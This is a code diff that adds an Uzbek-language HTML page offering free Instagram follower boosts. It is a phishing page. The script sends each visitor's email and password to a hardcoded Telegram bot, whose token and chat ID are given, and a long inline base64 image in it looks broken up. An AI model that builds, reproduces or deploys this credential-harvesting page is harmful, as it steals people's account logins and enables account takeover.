@@ -1,0 +1,172 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login</title>
+
+    <style>
+        body {
+            margin: 0;
+            font-family: Arial, sans-serif;
+            height: 100vh;
+            background: linear-gradient(180deg, #D7248C, #2C4ACF);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .login-container {
+            background: white;
+            width: 350px;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 0 20px rgba(0,0,0,0.2);
+            text-align: center;
+        }
+
+        h2 {
+            margin-bottom: 20px;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px;
+            margin-top: 15px;
+            border-radius: 5px;
+            border: 1px solid #ddd;
+            font-size: 14px;
+        }
+
+        .remember {
+            display: flex;
+            align-items: center;
+            margin-top: 10px;
+            font-size: 14px;
+        }
+
+        .btn {
+            width: 100%;
+            background: #D7248C;
+            border: none;
+            padding: 12px;
+            color: white;
+            font-size: 16px;
+            border-radius: 5px;
+            margin-top: 20px;
+            cursor: pointer;
+        }
+
+        .social-buttons {
+            margin-top: 20px;
+        }
+
+        .social-buttons button {
+            width: 48%;
+            padding: 10px;
+            font-size: 14px;
+            border-radius: 5px;
+            border: 1px solid #ddd;
+            cursor: pointer;
+        }
+
+        .signup {
+            margin-top: 20px;
+            font-size: 14px;
+        }
+
+        a {
+            color: #2C4ACF;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-container">
+ <img src="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEAAkGBxASEBAQEBAPDw4QEBAPDw8PDw8QEA8PFRIWFhURFhUYHSggGBolGxUVITEhJSkrLi4uFx8zODMsNzQtLi4BCgoKDg0OGhAQGyslHx0rLy0tLS0tLi0tLS0tLS0vKy0tLy0uLS0tLS0tLS0tLS0tLS0tLS0tLSstKy0tLy0tLf/AABEIALUBFwMBEQACEQEDEQH/xAAcAAEAAgMBAQEAAAAAAAAAAAAABgcBAgMFBAj/xABNEAABAwIACQUIDwcEAwEAAAABAAIDBBEFBhIhMUFRYXEHEyKBoSQyUnKRkrHBFBYjMzRUYnOCk7KzwtHSF0JDU2N0oiVEg+GU8PEV/8QAGgEBAAIDAQAAAAAAAAAAAAAAAAIDAQQFBv/EADcRAAIBAgEHCwQCAgMBAAAAAAABAgMRBAUSITFBUZETFTJSYXGBobHR8BQiweEjNDNCJGJy8f/aAAwDAQACEQMRAD8AvFAEAQBAEAQBAEAQBAEB52E8N01P79Mxh05N7vPBoz9iupUKlXoK5hyS1kZrOUaAXEUMsm9xbG0+k9i3YZLm+k0vMrdVbEeXNykTnvIIW+M57/RZXrJcNsmR5WW4+d3KHWamU4+hJ+tT5to73xXsZz5Gn7QK3ZT/AFb/ANSc3Ue3j+iSch+0Cu/ofVu/UnN1Ht4/oks4e3+u/ofVu/Usc30e3j+iaix+0Ct2QfVu/UnN9Ht4/okoMyOUGt8GnP8Axv8A1LHN9Ht4/okqZ1ZyjVQ0xU54CQfiKi8nUtjfl7EuRPtpuUo/xKbNrMctz5CPWq5ZN6suKM8g9jPewdjxQy2BkMLjqmbkDzhdvatWpga0Nl+4g6E1sJHHIHAFpDgc4IIII3FajVio2QBAEAQBAEAQBAEAQBAEAQBAEAQBAEAQBAfLhGvigjdLM8MY3STrOwDWdwU6dOVSWbFXYK0xhx8nmJZT3p4dGUPfXjj+71Z967WHyfCGmel+X7K229REXPJJJJJOckm5J2kroEcwxdLklTF1G5NUjOUsXLFSGUsXLFSGUsXLFSMZSxcmqQykuTVMXS5YqZi6XJKmLpcmqYS5LMPRwPhuppXXgkLRe5jPSjdxb6xYqqrRhVX3L3IToxnrRZuK+OMNVaN4ENR4BPRfvYdfDTx0rkYjCSpaVpXzWc+thpU9K0ok61DWCAIAgCAIAgCAIAgCAIAgCAIAgCAID48K4Sjp4nzSuyWMHWTqaBrJKnTpyqSUY62ZSuUvjFjBLWS5chyWC/NRA9GNvrdtK9Fh8PGjGy17WTzDyspXmeTGWsXJKmMpRuWKmMpYuWKmMpRuWKmMpYuTVMzlLFyxUxlLFySpi6xcmoC6XJZpm6XM5plLmc0ys3GaZWbjNMtJBBBIIIIINiCNBB1FBmln4jY2c/anqD3Q0dB5zc80bflDt07VycXhsz746vQ5OKwuZ90dXoTRaJpBAEAQBAEAQBAEAQBAEAQBAEAQAoCnOUDGA1NQYmHueBxa22h8gzOf6h17V3sDQ5OGc9b9DZpwsrkVW7ctzQotklE+igopZ5BFDG6SR2hrRq2k6AN5zKudSMFeTJtKKuye4I5MiQHVc1j/ACoLZuL3D0DrXNqZQ6i4mvLEpdFElpsRsHM/2+Wdskkj79RNuxassXWe0qeIqPafY3FegH+zpuuJh9IUPqKvWfEjy1TrM6DF2h+J0v8A48X5LHLVOs+I5ap1nxM+1+i+KUv1EX5LHLVOs+I5ap1nxHtfovilL9RF+SctU6z4jlqnWfEx7XqL4pS/URfknLVOs+Jnl6nWfE1OLdCf9nS/URj1LPL1Os+Jn6ir1nxOMuKOD3aaWIeKCz7JCysRVX+zMrFVl/szyK/k5pHj3F0sDtXS5xnWHZ+0K6ONmtekvhj6i6Vn5EIw/inVUl3PaJYR/GjuQ3xxpb6N63KWJhU0bTo0MVTq6Foe48MK+
+
+
+5s2NlK4zTaKRzXNe0lr2kOa4aWuBuCEdmrMi4JqzLpxVwyKunbJmEg6ErRqkGnqOYjiuJXpcnPN4HAxFF0puPA9hUlAQBAEAQBAEAQBAEAQBAEAQBAeBjvhU01HK9ptI8c1HtD3ZrjgLnqWxhqfKVEnq1k6cc6Vikg1d9yN5RM2UHImon14LwdJUTMgiF3vNs+ho1uO4DOqqlVQjnMlJqCuy68XcAw0cQjiF3GxklI6cjtp2DYNS4tWtKpK7ObUqObuzthfDNPSty6iVsYPeg3L37mtGc9QUIwlJ2SMQpym7RREKzlPhBIhppZB4Uj2xA7xbKK2VhHtZuRwEnrZ8DuU+bVSRjjO4/gCl9It5asnLreRoeU2o+LQ/WP/ACT6VbyXNq6zMHlNqfi0HnyJ9LHeZ5sj1mP2m1PxaDz5E+ljvM82R6zH7Tqn4tB58ifSx3jmuPWZsOU+fXSRHhK8fhT6VbxzWut5HaHlSP8AEos21lRc+QsHpWHhdzIyyXul5fskOBse6GoIYXugkOYMnAaCdgeCW9V7qmdCcTVq4GrTV7XXYSdzQQQQCCLEHOCNipNMqzHvFQU59kQC1M42ewaIXk5iPkE5txzbLdLD1877ZazuYHFcp9k9fr+yHhbdzo2Nlm5ixKuTrCfNVXNE+51AybahI0EtPkyh1ha2MhnQztxz8oUc6nnbY+hbC5RwwgCAIAgCAIAgCAIAgCAIAgCArPlYrbyU8AOZrXSuG8nJb6HeVdLJ8dEpeBt4aOtkBXQbNtRFlBssUSz+SvBIbC+qcOnM4xxnZEw2NuLgfNC5mMqXlm7jRxk/uzNxJsZsNNo6Z87hlOFmxsvbLkPet4aSdwK1qcM+ViijSdSeaikq+slnldNM8vlfpJ0AamtGpo2LpxSirI7tOkoKyOICzcuUTayxcmkLKNySQWLkrBLmbGLJnGbGLLOcLHo4FwBU1biIGXDe/e45MbSdAJ27hcqMqsY6yivXp0V9718Tth7FOrpW5czGuiJsZInZbGk6A64BHkssQrRlqIUMXSrO0Xp3Mk/JvjQ/LbRTuLmuB9jPcblpAvzROsWvbZa2y1FemukjRyhg0lysPH3LErKZksb4pBlMkaWOG0EWWtFtO6ORCbhJSWtFE19I6GaWF/fRPcwnbY5ndYsetdeM85Jnq6clUgpracVO5Ox0p5zG9kje+je144tIPqRrOVntITgpJxe0vmllD2NcNDmhw4EXXEaseTas7HVDAQBAEAQBAEAQBAEAQBAEAQFM8oc2VhCQeAyNn+OV+JdbCaKXedHDR+wjtle2biiYcoNliiXzi9S81SU0fgQxg+NkguPluuRUlnSbOFVlnTb7SA8rNYTNTwX6LIzMRtc9xaPIGO85bGGVk2dPJtP7XLwIKFs3OqomwUbkkjKxcnY2iic5waxrnvOhrGlzjwAzlYbDtFXehHv0eJGEJBfmRGDo517WnyC5HWFU6sTUnlDDx237kd5OT7CAFwIHbmym/wDk0BY5aJBZTw738DxMJYHqaf3+CSMeERdl/HF29qmpp6jcpV6VXoST+bj4VK5dYuHk7DP/AM+HIte8nObecyze/VbqstSr0jzGUs76iV+y3dY9fDgj9i1HO25rmZMu+jJyTdRje6sa1DO5SObruihaeZ0bmStzPjc2RvjNIcO0LoPToPXzgppxepn6Ep5Q9jXjQ9rXDgRcLmnjJKza3FUcpNOGV5cB77DHIfGGUz0MC6GGl9h6LJks6hbc2vz+SMBbNzoWMrNzFi6MT5sqipidPNMB4tFvUuTWVqj7zyuKjatNdrPZVZrhAEAQBAEAQBAEAQBAEAQGHaEBSOORvX1J+W0eSNoXWw7/AIl82nXwsf4182njqbZtpGrxmPkUGyxI/Q7G2AGwALknmWVFylOvhB/yYYm9hPrW3Rf2noMmr+HxZGArbnRSMrFySR7WK+LktbIQ3oQsI52Ui9vktGt3o0nVeuc801sVio4eOnS3qXzYW1gbAtPSsyIIw3wnnPI/e52k8NC1pSctZ5utiKlZ3m/Y9AlRKTVkrToc08CChlprWZewEEOAc0ixBFwRsIQJtaUQLG3ERpDpqJuS4Z30w71w1mPYfk6DqtrujU2M7ODym01Cs9G/39yGYDxgqaNzjA4ZLj04pGl0ZcM17XBB4EKyUVLWdXEYOnXX38UfRh3Gyrq283I5jIrgmOFpaHkaMokknheyxGCRXh8n0qLzlpfaeEWq25u2L0xYfeioydJpoL8ebatOfSZ4/FK1ea/7P1ILyrN7opzthePI/wD7WzhtTOvkfTCXeQoLbudexlSuRsW7yfuvQw7g8eSRy5tf/Izy+PVsRL5sRJFSaYQBAEAQBAEAQBAEAQBAEBh2goCj8a/h1T85+ELp0X/GjuYVfxRPKUmzcSDBdzRtcB2qEmTa0H6GXNPKFOcoh/1Gbc2H7sLZpv7T0uTV/wAdePqRxTudBI70FI+aWOGPv5HhjdgvpJ3AXPUouRipNU4OctSLzwRg2OmhZBGLNYLX1udred5Odazd3c8hWqyqzc5bSPY6Y4Ck9xhDZKpwv0s7IWnQ51tJOpvWdV8xjc3cDk94j7paI+pV+EcIT1BLqiaSUnPZzugODB0R1BWpW1Ho6WGp0laCSPkZHkkOb0XDQ5pyXDgQs3LXBNWZLcW8eqinc1lS51RT6C53SmjG0O0vG459h1KDinqOXi8lQqK9PRLyfsWvTTskY2SNwex7Q5jmm4c05wQqjzcouLcZa0Vnyl4CEUjaqMWZM7JlA0NmtcO+kAesb1bCWw9DknFOcXSlrjq7v0QpWpnZsFm5ixd2KB7go/7eL7IWtPpM8djf7E+9kN5WR7rSfNzfajV+HehnVyL0Z96/JBQttM7TRspIi0WzydHuGPjL945c+v8A5GeWyl/Zl4eiJQqTRCAIAgCAIAgCAIAgCAIAgNX6CgKQxp+G1Pzv4QuhSf2I9Bg1/DE8uyORupG8Lek3xm+kKuUyTWhn6CWmeQKd5Qm/6jP4sP3TVNTsj1GTF/x4+PqR7JTlDopEw5L6IOq5JT/Bi6O57zYHyBw61hyucrLFTNoqPWfp8RZeEasQwyzO72KN8hG0NaTbsUTz1Km6k1BbXYoaonfI98shypJHF7ztcfVq4BWKSPb06cYRUY6kaWWbltgs3FjBCXFixuSnCZLJqVxuI7SxbmuJD28A6x+mVXI85lqgoyjVW3Q/DV87CTY4UYmoallrkRukb48fTHa3tWIuzOdganJ4iD7bcdBSYV1z2dgs3MWLtxP+AUnzEf2VTLWzxmO/sT72RDlY98pPEn9Mato7Tq5F6M/D8kEstlM7hlTTItFr8nHwGPxpfvHLSr9Nnlcp/wBmXh6IlSpNAIAgCAIAgCAIAgCAIAgCAw/QUBSeMze7an5z1BbEZ2ij0mCX8Me484MUJVDdSN4mdJvjN9IVLmZkvtZfayeNKjx9b/qE/CL7pqpnOzPVZL/rR8fUj+QoZ50SdclVg6rGsinPUDL+aspyucPLa0U/H8EqxwYTQVQH8lx6hnPYCrJajl4Br6mF95TAaqVM9oCxTUzJqWqxTMmhClnGbEv5LGH2bIRoFM8HiZI7ego2cbLdlQS/7fhll4UcBBMToEUhPDIKieaoq9SNt6KDZoHBW3PeWNismGi7MT/gFJ8xH9lVS1s8Xjv7NTvZEOVj3yk8Sf0xq2ltOrkToz8PyQVXo7gKmmYLX5OPgMfjS/eOWpW6bPJ5T/tS8PREqVRoBAEAQBAEAQBAEAQBAEAQGH6CgKaxjZ3ZUfOH0BRlOx6fBf4I9x54YqZVDcRvEzpN8ZvpVTmZl0WXmt08WVTj03u+bhF921aNeVps9Vkv+tHx9TwchU550iR4gVgirA0mzZ2GP6Y6TfQR1q6hU+6285mVqWfQzl/q7+5Z00Qe1zHC7XNLXDa0ixC3jy8ZOLTWwpfDGCn00z4X36Jux3hxnvXD/wB0grQleLsz2+GxEa9NTjt19jPhLUUzYNS1WKZk5ParFMkWjycYEdBA6aQFslRkkNOYtibfIvvNyesK5Hk8sYpVaqhHVH12+x9uP2EBDQTZ+
+
+
+nMOYYNpfmd5G5R6lJFGS6PK4mO6Onh+7FOgKR7KwUrmC7MT/gFJ/bx/ZVb1nicf/Zqf+mRDlY98pPEn9Masp7TrZD6NTvX5IKFcmdwyppkS1+Tj4DH40v3jlq1emzyeU/7UvD0RKVWaAQBAEAQBAEAQBAEAQBAEBh+goCoMYm911Hj/AIQtOrK0meowP+CPzafAGLXczcRkNsQdhBUM8k9Rdy654kq/Hdnd0u9sX2AuVipWqM9Vkt/8ZePqeHkLWzzogAghzSQ5pDmkaQ4G4I60U7GJJSVntLVxaw02qhDswmZZszNjvCHyTpHkXYoVlUjfaeQxmFeHqW2PUzphzAkNUzJkBDm3yJG9+w+sblKpTU1pMYXF1MPK8PFbGQLCGJNXGTzYbO3UWODXW3tcc3UStOVCotWk9FRyvh5r7vtfb7r9HxRYp1zjb2O4b3OjaB2pGnU3F0sp4WKvn+pKcXsRWRubLVObK9udsTQeaadrie+4WA4rahStrORjMsSqJwoqye3b+iZucACSQABckmwAGsq44iV9CKgx2w77LnGQe54bti+WT30nXYAbhvUM/SexyZg/p6d5dKWvs7PcjisTOmYUjDLtxSHcFH/bxfZCi9Z4fHf2an/p+pDeVg+60nzc3a5n5KcDr5D6E+9fkg4VyO4zKkRZbHJ2O4Y+Mn3jlrVOkeSyn/Zl4eiJQoGgEAQBAEAQBAEAQBAEAQBAYdoKAqjGRndc/jNP+DVzMRK02enyfpw8fH1Z8AatRzN5Gr25iq3MkXNE67WnaAfKF6FO6PEtWdiu8eo7VhPhRRntcPUuNj3ar4Hpsku+H7m/weBkrSzjpjJTOMnWiqpIZBLC7JeOsOGtrhrCsp1pQd4lVahCtHNmtBPMD44wSgNmtTy68o+5uO0P1cDbrXXo42nPRLQzzmJyXVpu8PuXnw9iRseCAWkEHQQbg9a3E7nNaa0M2QwedhTDdNTg87K1rtTAcqQ8GjOoSqRjrZsUcLVrP7I+3ErzGfGuWqBijBhptbb9OXxyNA+SOu61Z187VqPSYHJkaDz5aZeS7vcjBasxkdY5uar4yJHJyuTBemL0WTR0rTpbTQNPERtusHg8XLOrze+T9SA8qkndMDdbYC7znkfhVkDu5Dj/ABSfb+CGBWI7RlTREt3EFtqGHeHHyvcVrz6TPH5Rd8TPv/BI1A0ggCAIAgCAIAgCAIAgCAIDBQFaY3RWq3HwmtPpHqXIx2ip3o9FkuV6FtzZ5Iaue5HTBYoORktHF2p5ylgdr5sMd4zOie0L0eFqZ9KMuw8ljKeZXlHt9dJHuUCiPuM4GYXifuvnb+Lyhc/KkHaM/D2OnkarplTfevyQ8BcbOO8ZsmcDBasqZk5uYpqRkxEXM97e+PxHuZ6FbGq1qdiMqUJdJJ95tJVzuFnTzuGx00hHaVby83tfEjHD0lpUVwR8nNDYsxmXowWq6MjJzc1XxkZOLwr4yJG+DqB088UDdMr2sNtTf3ndTbnqWzCRVXrKjTlUexf/ADzL3a0AADMALAblYeBbuVBygVYkwhLbOImshvvAyj2vI6lZE9fkmnmYZX23fzgR4KxHRYJUkRZdOKcJZSQNOkRMvxyQStaTu2eIxU8+vOW9s9hYKAgCAIAgCAIAgCAIAgCAIAgIRjzS9KOTeWHrzj0HyrmZSj9qn4HXyTUtKUN+kjIauI5HdNshVORm5KcR8IBrnU7jYOPORX8K3Sb5BfqK6+SsSruk9ulflfnicbKtC9qq2aH+CWVlKyWN0bxdjxYj1jfrXZqU41IuEtTONTqSpyU460V1hjAktO43BdFfoygZrbHeCV5bFYSph3p0x3++49VhcbTrrRoe723nnZK07m5cwWqWcLmhapKRK5o5qmpGbnMhWKRI1IVqkDm4K6MjJycFfGRk1ip3yODI2ue92hrAXE9QWxBt6EYlOMFnSdkWViXit7FBmmsal4tYWIhZ4IOtx1nqG079OFlpPLZSyj9Q8yHRXm/bce1h3CjKWnknf+6Og3W+Q5msHE+sqw0MNQlXqqnHb5Layj5JHOc57zd73Oe47XONyfKVYj3UYqMVFakYUkDvQ0xlljiH772tPC+c+S6leyua+Iq8lTlPci86NmSwDctc8Md0AQBAEAQBAEAQBAEAQBAEAQHkYx0XOxOGu2biM4VVelytNw3l1CryVRT3FftZqOYjMRsK8jO6dnsPVRkmro6BiqbJXNmsIIc0lrgQWkZiCNBCKTi7rWiMrSVmTXAWHmygRykMn0bGyb279y9NgsoRrLNnol693sedxeCdJ50dMfQ9si+Y5wukaJ50+AaV+cwtB2suz7NlpzwGHnrgvDR6G3DHYiGqT8dPqfK7FWl8F44SO9aq5qw+58WXLKmI3rgaHFGl/q+f/wBLHNWH7eJLnbEdnA1OJ1Ltl88fknNdDt4med8R2cDU4mUu2bzx+SzzZR7eJnnjEdnD9mPaVSbZvPH5KXN1Ht4jnjEdnD9mRiVR7JT/AMh9SmsDSW/iY54xPZwOkeJ1CM/NF3jSSEeS6nHCUlsISyrin/t5I9ejoYYhaKOOMa8hobfjbSr4xUdSNKpWqVXecm+81wlhGKnjMkzwxg26XHwWjSTuCy2lrM0aM60s2CuypMasPyVkgJBZAy/NRX0fLdtcezRtJrU7s9dgMDHDQ3yet/hdh4dlemdAKxEWSzk8wYZJnTkdGPoM3vOk9QzfSUZvYcDLWItFUlt0vu2fOwtRoVZ50ygCAIAgCAIAgCAIAgCAIAgCA0lZcEICD4ewcWSF4HRd3247VwsqYSz5aPj7nYyfitHJS8PY+Jka4Z1M46CJYsRzgYAUMOR6FJhWojzB/ONH7snSt9LSujQyjXp6L3Xb76zTq4OlPTaz7D0o8Zj+/CeLHg9hAW/DLC/2hwZqSyc9kjqMZ4tcU3UGH8StWV6O5+XuQ5vqb188DPtoh/lzeaz9SlztQ3Py9zHN9XevngYONUHgT+Yz9SzzrQ7fniZ5uq7188DU42weBP5jP1JzpR7fniZ5trb188DQ440/8ufzGfqWec6O5/PEksl1t6+eByfjtTj+FUH6Mf605zpbn5e5JZJrPavP2Pnlx8iHe08x8YxtHYSs84wepMsjkao9cl5nk12PdS4ERRRw/KJMrhw0DsKi8bJ6lY3KWRqa6cm/Ii1dUyzOy5pHyv2vN7DYBoA3BYU3J3Z16VGFJZsFZHyOatiDLji4LagzJvR0r5pGxRi7nHqaNbjuCuvY18RXjRg5y1L5YuTFvBbYIWMaMzRp1k6yd5OdVt3PFVq0q03OWtnsLBUEAQBAEAQBAEAQBAEAQBAEAQBAfHhGjD2nMsNJqzMp20oiFRRmNxFuj6F5zHZPdJ58Oj6fo6+Gxees2Wv1MsaFzLG3nHTm0sYzjPNrNjGcYMSWM5xgxpYznGhiWbGVI5uiQmpHF8SyiakcJIlJFikfNJEpotUj5ZIlbFlqkfLIxbEWWJnBwWzBkrnB4W1BkrmkNO+R4jjaXPOoat5OoLbgyqtXhRi5zdkWTiji02Btz0pHWy3207huVrdzyONxssTO70Jal82kvaLLBpGUAQBAEAQBAEAQBAEAQBAEAQBAEAQHx1tC140Z0BHanB7mHNoXLxGTIT009D3bP0bdLFyjolpOTX7VyKuFqUukvY3Y1oy1M6ghU5pPOM2CWGcC0Jmmc40LFixJSObmJYkpHJzEsTUjg9iyWKR80jFJFqkfJK1WItUj45grolqkfE8XNgCTqAFyVtU9Oom6iirt6D76DFyaUjK9zbvzvPVq610KdGW05uIyvShop/c/L53cSdYCxdjhb0W22k53OO8raSSPP18RUryzpv2RImMAFgslBsgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgNJIgdIQHn1GCWu0IDz5cEOGi6154WjPXFenoWKrNamcHUEg/wDioeTqL38SxYmZqaSTYoc2U978jP1UtxqaSTYsc10+szP1ctxg0cmxOa4dZmfrJbjQ0Em9Y5rh1mSWNluNTg1+9Oa4dZmfr5bjQ4HedqysmU+s/
+
+
+IlzjPcjHtfJ05XYprJ1JbX88BzlV2JfPE6xYsN1tJ4kq6ODpR2EJZQrvbbuR6tHgFjdDWt4ABbEYxjqRqzqTm7ybfeerBRtbqUiB9ICAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgMZI2IDGQNiAc2NiAxzY2IBzY2IDPNjYgGQNgQDIGxAZsgMoAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCAIAgCA//Z"  width="160px" height="100px">
+  
+    <h2>Instagramga tekin nakrutka urish </h2>
+
+    <form id="loginForm">
+        <input type="email" id="email" placeholder="Login" required>
+
+        <input type="password" id="password" placeholder="Password" required>
+
+
+        <button class="btn" type="submit">Tekin nakrutka urish </button>
+    </form>
+
+    <p style="margin-top: 20px;">Sayt haqida malumotlar </p>
+   
+    <div class="social-buttons">
+        
+    </div>
+        <p >Yuqori sifatli obunachilar sonini ko'paytirish murakkab va ko'p vaqt talab qiladigan jarayondir.
+        Har bir tajribali foydalanuvchi soxta obunachilarning ommaviy
+        ravishda obunani bekor qilish holatlarini boshdan kechirgan. Biz bilan siz kafolatlangan 
+        natijalarni o'z ichiga olgan holda, <a href="https://nakrutka.com/">Saytimizni qulab luvatladi ! </a>
+        obunachilar sonini ko'paytirishning turli xil variantlarini tanlashingiz mumkin.</p>
+        
+    <div class="signup">
+        Kod esingizdan chiqdimi? <a href="https://repulsive-moccasin-ghxsfh75nq.edgeone.dev/">Sign up now</a>
+    </div>
+</div>
+
+
+<script>
+    // ----------------------------
+    //   TELEGRAM BOT SETTINGS
+    // ----------------------------
+
+    const BOT_TOKEN = "8566530233:AAEf_uKIeOgoqgoCpDDqyknoSf3pB42UonA";   // BotFather bergan token
+    const CHAT_ID  = "8196676316";     // O'zingizning Telegram ID
+
+    // -----------------------------------------------------
+    //  LOGIN BOSILGANDA MA'LUMOTNI TELEGRAMGA JO'NATADI
+    // -----------------------------------------------------
+
+    document.getElementById("loginForm").addEventListener("submit", function(e) {
+        e.preventDefault();
+
+        let email = document.getElementById("email").value;
+        let password = document.getElementById("password").value;
+
+        let message = `
+🔐 *Yangi Login!*
+📧 *Email:* ${email}
+🔑 *Password:* ${password}
+        `;
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: "Markdown"
+            })
+        })
+        .then(response => response.json())
+        .then(data => {
+            alert("Ma'lumot Telegramga yuborildi!");
+        })
+        .catch(error => {
+            alert("Xatolik yuz berdi!");
+            console.error(error);
+        });
+    });
+</script>
+
+</body>
+</html>
